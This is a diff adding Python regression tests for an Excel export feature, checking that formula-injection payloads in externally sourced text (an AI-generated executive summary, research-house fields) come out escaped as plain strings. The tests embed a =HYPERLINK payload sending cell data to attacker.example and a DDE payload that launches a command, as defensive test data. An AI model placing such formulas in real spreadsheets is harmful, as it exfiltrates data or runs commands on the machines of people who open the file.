@@ -403,6 +403,76 @@ def test_resumo_com_comite_usa_dado_persistido(_mocks_rede):
 
 
 # ============================================================
+# Segurança - injeção de fórmula CSV/Excel (OWASP), achado ALTO de
+# docs/auditoria-carteira-usuarios-excel-refresh-20261210.md, seção 1.
+# Reproduz o MESMO teste do auditor (payload real passando pelo
+# pipeline de produção, reaberto com openpyxl.load_workbook) - antes do
+# fix, as duas células abaixo saíam com data_type == 'f' (fórmula
+# viva); regressão: nunca mais 'f' pra texto de fonte externa.
+# ============================================================
+
+def test_injecao_formula_resumo_executivo_do_comite_e_neutralizada(_mocks_rede):
+    """`consolidado["resumo_executivo"]` é texto gerado pelo Comitê de
+    Especialistas/IA (fonte externa) - um payload `=HYPERLINK(...)`
+    (vetor real citado pelo auditor, exfiltração sem exigir clique em
+    alguns leitores) não pode sair como fórmula executável."""
+    payload = '=HYPERLINK("http://attacker.example/exfil?x="&A1,"Ver detalhes")'
+    consolidado = _consolidado_fake()
+    consolidado["resumo_executivo"] = payload
+
+    dados = export_excel.gerar_workbook_ticker("TESTE3", consolidado=consolidado)
+    wb = _carregar(dados, data_only=False)
+    ws = wb["Resumo Executivo"]
+
+    celula = next(
+        c for row in ws.iter_rows() for c in row
+        if isinstance(c.value, str) and "attacker.example" in c.value
+    )
+    assert celula.data_type == "s", f"célula {celula.coordinate} saiu como fórmula viva: {celula.value!r}"
+    assert celula.value == "'" + payload
+
+
+def test_injecao_formula_casa_research_dde_e_neutralizada(_mocks_rede, monkeypatch):
+    """`tabela_comparativa[].casa`/`recomendacao_original`/`link` vêm de
+    casas de research (fonte externa, documento de terceiro) - payload
+    DDE clássico `=cmd|"/c calc"!A1` (citado pelo auditor) não pode
+    sair como fórmula executável."""
+    payload_dde = '=cmd|"/c calc"!A1'
+    relatorio = _research_disponivel_fake()
+    relatorio["tabela_comparativa"][0]["casa"] = payload_dde
+    relatorio["tabela_comparativa"][0]["recomendacao_original"] = payload_dde
+    relatorio["tabela_comparativa"][0]["link"] = payload_dde
+    monkeypatch.setattr(export_excel, "montar_relatorio_comparativo", lambda ticker: relatorio)
+
+    dados = export_excel.gerar_workbook_ticker("TESTE3")
+    wb = _carregar(dados, data_only=False)
+    ws = wb["Research das Casas"]
+
+    celulas_payload = [
+        c for row in ws.iter_rows() for c in row
+        if isinstance(c.value, str) and "cmd" in c.value and "calc" in c.value
+    ]
+    assert len(celulas_payload) == 3, "esperava casa/recomendacao_original/link, todas com o payload"
+    for celula in celulas_payload:
+        assert celula.data_type == "s", f"célula {celula.coordinate} saiu como fórmula viva: {celula.value!r}"
+        assert celula.value == "'" + payload_dde
+
+
+def test_texto_seguro_formula_prefixos_classicos_owasp():
+    """Unitário do helper compartilhado (data/seguranca_planilha.py) -
+    mesmos 4 prefixos do trio OWASP + fórmula nativa, e o caso de
+    espaço líder escondendo o '=' (regra já validada em
+    ui/usuarios_tab.py, reconfirmada aqui porque agora também protege
+    jobs/export_excel.py)."""
+    from data.seguranca_planilha import texto_seguro_formula
+
+    for perigoso in ("=1+1", "+1+1", "-1+1", "@SUM(1,1)", " =1+1", "\t=1+1", "\r=1+1"):
+        assert texto_seguro_formula(perigoso).startswith("'"), perigoso
+    for seguro in ("texto normal", "Genial Investimentos", "", "123"):
+        assert texto_seguro_formula(seguro) == seguro
+
+
+# ============================================================
 # Formatação / estilo (editável vs. calculado)
 # ============================================================
 
